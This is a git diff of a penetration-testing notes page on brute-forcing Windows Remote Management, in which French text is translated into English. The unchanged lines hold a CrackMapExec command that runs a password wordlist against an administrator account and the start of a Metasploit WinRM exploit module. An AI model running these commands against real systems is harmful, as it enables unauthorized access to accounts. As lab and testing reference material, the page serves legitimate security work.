@@ -2,9 +2,9 @@
 icon: windows
 ---
 
-# Evil-WinRM - Force brute
+# Evil-WinRM - Brute force
 
-**CrackMapExec** est utilisé pour effectuer des attaques de brute force sur WinRM :
+**CrackMapExec** is used to perform brute force attacks on WinRM:
 
 ```bash
 crackmapexec winrm 10.10.10.10 -u administrator -p /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
@@ -12,7 +12,7 @@ crackmapexec winrm 10.10.10.10 -u administrator -p /usr/share/metasploit-framewo
 
 <figure><img src="../../.gitbook/assets/{21DC79D9-27CE-4F23-8129-A3EC175EB126}.png" alt=""><figcaption></figcaption></figure>
 
-Utilisation de **Metasploit** avec un module dédié à WinRM :
+Using **Metasploit** with a module dedicated to WinRM:
 
 ```bash
 use exploit/windows/winrm/winrm_script_exec
